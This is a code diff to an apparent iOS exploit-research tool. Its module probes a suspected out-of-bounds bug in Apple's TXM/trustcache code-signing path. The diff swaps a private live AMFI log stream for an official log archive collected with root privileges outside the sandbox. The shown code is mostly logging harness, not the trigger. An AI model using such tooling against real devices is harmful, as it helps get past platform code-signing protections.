-            } @catch (NSException *ex) { [gKPTLiveNotes addObject:[NSString stringWithFormat:@"LV %@ initWithSource:nil exc=%@", scn, ex.reason ?: @"?"]]; }
-        }
-    }
-
-    // Activate each candidate stream (up to 5) and keep them alive in globals
-    int actCount = 0;
-    for (NSDictionary *d in streams) {
-        if (actCount >= 5 || gKPTLiveObjCnt >= 8) break;
-        id st = d[@"obj"];
-        if (!st) continue;
-        @try {
-            SEL sq = NSSelectorFromString(@"setQueue:");
-            if ([st respondsToSelector:sq]) {
-                ((void (*)(id, SEL, id))objc_msgSend)(st, sq, queueObj);
-            }
-            // Handler setters: prefer streamHandler on LiveStream, eventHandler as alt on same object
-            SEL mainSetter = nil;
-            if ([st respondsToSelector:NSSelectorFromString(@"setStreamHandler:")]) mainSetter = NSSelectorFromString(@"setStreamHandler:");
-            else if ([st respondsToSelector:NSSelectorFromString(@"setEventHandler:")]) mainSetter = NSSelectorFromString(@"setEventHandler:");
-            if (mainSetter) ((void (*)(id, SEL, id))objc_msgSend)(st, mainSetter, hbCopy);
-            SEL ihs = NSSelectorFromString(@"setInvalidationHandler:");
-            if ([st respondsToSelector:ihs]) ((void (*)(id, SEL, id))objc_msgSend)(st, ihs, ibCopy);
-            SEL ehs = NSSelectorFromString(@"setErrorHandler:");
-            if ([st respondsToSelector:ehs]) ((void (*)(id, SEL, id))objc_msgSend)(st, ehs, ebCopy);
-            SEL sf = NSSelectorFromString(@"setFlags:");
-            if ([st respondsToSelector:sf]) ((void (*)(id, SEL, uint64_t))objc_msgSend)(st, sf, (uint64_t)0x27);
-
-            // Activate
-            NSString *actUsed = nil;
-            SEL aDate = NSSelectorFromString(@"activateStreamFromDate:");
-            SEL aPlain = NSSelectorFromString(@"activate");
-            SEL aLastBoot = NSSelectorFromString(@"activateStreamFromLastBoot");
-            if ([st respondsToSelector:aDate]) {
-                NSDate *fromD = [NSDate dateWithTimeIntervalSinceNow:-5.0];
-                ((void (*)(id, SEL, id))objc_msgSend)(st, aDate, fromD);
-                actUsed = @"activateStreamFromDate:";
-            } else if ([st respondsToSelector:aPlain]) {
-                NSMethodSignature *sig = [st methodSignatureForSelector:aPlain];
-                if (sig && [sig numberOfArguments] == 2) {
-                    ((void (*)(id, SEL))objc_msgSend)(st, aPlain);
-                    actUsed = @"activate";
-                }
-            } else if ([st respondsToSelector:aLastBoot]) {
-                ((void (*)(id, SEL))objc_msgSend)(st, aLastBoot);
-                actUsed = @"activateStreamFromLastBoot";
-            }
-            gKPTLiveObjs[gKPTLiveObjCnt++] = st;
-            actCount++;
-            [gKPTLiveNotes addObject:[NSString stringWithFormat:@"LV activated cand '%@' cls=%@ mainSetter=%@ hasQueue=%d hasFlags=%d act=%@",
-                                      d[@"desc"], NSStringFromClass([st class]), NSStringFromSelector(mainSetter),
-                                      [st respondsToSelector:sq], [st respondsToSelector:sf], actUsed ?: @"NONE"]];
-        } @catch (NSException *ex) {
-            [gKPTLiveNotes addObject:[NSString stringWithFormat:@"LV activate '%@' exc=%@", d[@"desc"], ex.reason ?: @"?"]];
-        }
-    }
-    usleep(500000);
-    [gKPTLiveNotes addObject:[NSString stringWithFormat:@"LV pre-matrix status cb=%llu inv=%d err=%d errDesc=%@ amfi=%lu",
-                              (unsigned long long)gKPTLiveTotalCb, gKPTLiveInvFired, gKPTLiveErrFired,
-                              gKPTLiveInvDesc ?: @"nil", (unsigned long)gKPTLiveAMFI.count]];
-}
-
-static void KPXT_LiveAMFIStopAndAppend(NSMutableString *report, NSString *docsDir) {
-    usleep(700000);
-    for (int i = 0; i < gKPTLiveObjCnt; i++) {
-        id st = gKPTLiveObjs[i];
-        if (!st) continue;
-        SEL inv = NSSelectorFromString(@"invalidate");
-        if ([st respondsToSelector:inv]) {
-            @try { ((void (*)(id, SEL))objc_msgSend)(st, inv); } @catch (...) {}
-        }
-    }
-    usleep(200000);
-    @synchronized (gKPTLiveLock) {
-        NSUInteger cb = gKPTLiveTotalCb;
-        NSArray *amfi = [gKPTLiveAMFI copy] ?: @[];
-        NSArray *kern = [gKPTLiveKernel copy] ?: @[];
-        NSArray *smp = [gKPTLiveSample copy] ?: @[];
-        KPXT4Out(report, @"=== LiveStream around matrix summary cands=%d cb=%llu amfi=%lu kernelAmfi=%lu inv=%d err=%d errDesc=%@ ===",
-                 gKPTLiveObjCnt, (unsigned long long)cb, (unsigned long)amfi.count, (unsigned long)kern.count,
-                 gKPTLiveInvFired, gKPTLiveErrFired, gKPTLiveInvDesc ?: @"nil");
-        if (gKPTLiveNotes.count) {
-            NSMutableString *ns = [NSMutableString string];
-            for (NSString *n in gKPTLiveNotes) {
-                if (ns.length > 24000) { [ns appendString:@"...LVDUMP truncated...\n"]; break; }
-                [ns appendFormat:@"  %@\n", n];
-            }
-            KPXT4Out(report, @"=== LiveStream setup & method notes ===\n%@", ns);
-        }
-        if (amfi.count) {
-            NSUInteger lim = MIN(amfi.count, (NSUInteger)250);
-            KPXT4Out(report, @"=== Live AMFI lines (first %lu of %lu) ===\n%@", (unsigned long)lim, (unsigned long)amfi.count,
-                     [[[amfi subarrayWithRange:NSMakeRange(0, lim)] componentsJoinedByString:@"\n"] stringByAppendingString:@"\n"]);
-        }
-        if (smp.count) {
-            KPXT4Out(report, @"=== Live first samples (up to 30) ===\n%@\n", [smp componentsJoinedByString:@"\n"]);
-        }
-        NSString *saveAll = [amfi componentsJoinedByString:@"\n"];
-        NSString *outP = [docsDir stringByAppendingPathComponent:@"txm714_live_amfi.txt"];
-        [saveAll writeToFile:outP atomically:YES encoding:NSUTF8StringEncoding error:nil];
-    }
-}
-
 @implementation KPTXMWindowBugModule
 
 - (instancetype)init {
     self = [super init];
     if (self) {
         _identifier = @"root.txm.window_l4_oob";
-        _title = @"TXM ECDSA Window L<4 v7.14";
+        _title = @"TXM ECDSA Window L<4 v7.15";
         _subtitle = @"24A446 rootfs trustcache-carrier CMS matrix (no access gate) + console_ring AMFI capture.";
         _icon = @"exclamationmark.shield.fill";
         _section = KPTestSectionRoot;
         _excludedFromRunAll = YES;
         _lastRunPassed = NO;
-        _statusSummary = @"Not run (v7.14 nudge deadlock fix + live stream)";
+        _statusSummary = @"Not run (v7.15 official logd snapshot archive)";
     }
     return self;
 }
 
 - (NSString *)runReport {
     self.lastRunPassed = NO;
-    self.statusSummary = @"Running v7.14";
+    self.statusSummary = @"Running v7.15";
     NSMutableString *report = [NSMutableString string];
-    [report setString:[NSString stringWithFormat:@"=== KexProofV6 TXM Bit-Reader L<4 Probe v7.14 marker=%s ===\n", "txm6-v18"]];
+    [report setString:[NSString stringWithFormat:@"=== KexProofV6 TXM Bit-Reader L<4 Probe v7.15 marker=%s ===\n", "txm6-v18"]];
 
     NSString *docsDir = KPXT4DocumentsDir();
     NSString *stagePath = [docsDir stringByAppendingPathComponent:@"txm_bug_stage.txt"];
@@ -3869,7 +3658,6 @@ static void KPXT_LiveAMFIStopAndAppend(NSMutableString *report, NSString *docsDi
 
             KPXT4Out(report, @"baseline c-base-orig skipped (avoid ANE exec stall); self-controlled variant pairs below");
             gKPTMatrixStartDate = [NSDate dateWithTimeIntervalSinceNow:-2.0];
-            KPXT_LiveAMFIStart();
             NSString *stageExecLocal = [docsDir stringByAppendingPathComponent:@"txm72_stage_exec.bin"];
             NSString *stageProfLocal = [docsDir stringByAppendingPathComponent:@"txm72_stage_prof.bin"];
             NSString *stageInfoLocal = [docsDir stringByAppendingPathComponent:@"txm72_stage_info.plist"];
@@ -4010,8 +3798,7 @@ static void KPXT_LiveAMFIStopAndAppend(NSMutableString *report, NSString *docsDi
             }
 
             gKPTMatrixEndDate = [NSDate dateWithTimeIntervalSinceNow:1.0];
-            KPXT_LiveAMFIStopAndAppend(report, docsDir);
-            NSString *verdict = (!ldBroken && cDone == cRuns.count) ? @"V714_MATRIX_COMPLETE_NO_REBOOT" : @"V714_MATRIX_STOPPED_OR_BROKEN";
+            NSString *verdict = (!ldBroken && cDone == cRuns.count) ? @"V715_MATRIX_COMPLETE_NO_REBOOT" : @"V715_MATRIX_STOPPED_OR_BROKEN";
             self.lastRunPassed = (!ldBroken && cDone == cRuns.count);
             KPXT4Out(report, @"Summary: runs=%lu done=%lu spawnOK=%lu trig=%lu skip=%lu broken=%d", (unsigned long)cRuns.count, (unsigned long)cDone, (unsigned long)cSpawnOK, (unsigned long)cTrig, (unsigned long)cSkip, ldBroken);
             KPXT4Out(report, @"VERDICT: %@", verdict);
@@ -4019,10 +3806,10 @@ static void KPXT_LiveAMFIStopAndAppend(NSMutableString *report, NSString *docsDi
                                   (unsigned long)cDone, (unsigned long)cRuns.count, (unsigned long)cSpawnOK, (unsigned long)cTrig, (unsigned long)cSkip, ldBroken];
             [KPLog.shared clearBreadcrumb];
             KPXT4Out(report, @"matrix done before session stop; console_ring drained after session+bulk teardown");
-            KPXT4SetDurableStage([NSString stringWithFormat:@"v714_module_completed verdict=%@", verdict]);
+            KPXT4SetDurableStage([NSString stringWithFormat:@"v715_module_completed verdict=%@", verdict]);
 
             // Root launchd runs Apple `/usr/bin/log show` directly (outside app sandbox; AMFI logs live in logd via os_log)
-            KPXT4SetDurableStage(@"v714_archive_copy_begin");
+            KPXT4SetDurableStage(@"v715_archive_copy_begin");
             NSString *archiveRoot = [docsDir stringByAppendingPathComponent:@"txm75.logarchive"];
             NSFileManager *fm = NSFileManager.defaultManager;
             [fm removeItemAtPath:archiveRoot error:nil];
@@ -4567,6 +4354,13 @@ static void KPXT_LiveAMFIStopAndAppend(NSMutableString *report, NSString *docsDi
             unsigned long ipLen = (unsigned long)[[NSData dataWithContentsOfFile:infoPlistPath] length];
             KPXT4Out(report, @"logarchive assembled at %@ Info.plist ok=%d bytes=%lu bootUUID=%@", archiveRoot, ipOK, ipLen, bootUUID);
             unlink(dirDump3.fileSystemRepresentation);
+            if (lsStarted && ls.active && ls.havePending) {
+                NSString *destO = [docsDir stringByAppendingPathComponent:@"txm_osca"];
+                NSMutableString *ioOSCA = [[NSMutableString alloc] init];
+                NSString *oArc = KPXT_LdRunOfficialOSLogArchive(&ldCtx, destO, ioOSCA);
+                KPXT4Out(report, @"official OSLogCreateArchive result=%@ sessionPending=%d active=%d", oArc ?: @"<none>", ls.havePending, ls.active);
+                KPXT6FlushBuf(ioOSCA);
+            }
 
         } @finally {
             KPXT6FlushBuf(srep);
